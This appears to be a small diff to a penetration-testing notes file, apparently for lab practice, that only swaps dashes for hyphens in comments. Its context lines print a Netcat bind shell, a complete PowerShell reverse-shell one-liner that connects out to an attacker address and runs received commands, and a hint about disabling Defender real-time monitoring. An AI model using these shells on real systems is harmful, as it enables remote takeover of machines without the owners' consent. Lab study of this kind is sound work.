@@ -27,9 +27,9 @@ On Windows: `C:\...>` prompt = cmd.exe; `PS C:\...>` prompt = PowerShell.
 
 ### Bind shell (Netcat)
 ```bash
-# Target (server) — start listener
+# Target (server) - start listener
 nc -lvnp 7777
-# Attacker (client) — connect
+# Attacker (client) - connect
 nc -nv 10.129.41.200 7777
 
 # Serve an actual Bash shell over the bound port (not just a TCP text pipe)
@@ -39,10 +39,10 @@ Bind shells are easier to defend against: inbound connections draw more firewall
 
 ### Reverse shell (Windows PowerShell one-liner)
 ```powershell
-# Attacker — listener on a common/trusted-looking port (443 = HTTPS, rarely blocked outbound)
+# Attacker - listener on a common/trusted-looking port (443 = HTTPS, rarely blocked outbound)
 sudo nc -lvnp 443
 
-# Target (cmd.exe) — PowerShell reverse shell one-liner
+# Target (cmd.exe) - PowerShell reverse shell one-liner
 powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.14.158',443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 
 # If Defender blocks ("malicious content" error), disable real-time monitoring (demo-only / test labs)
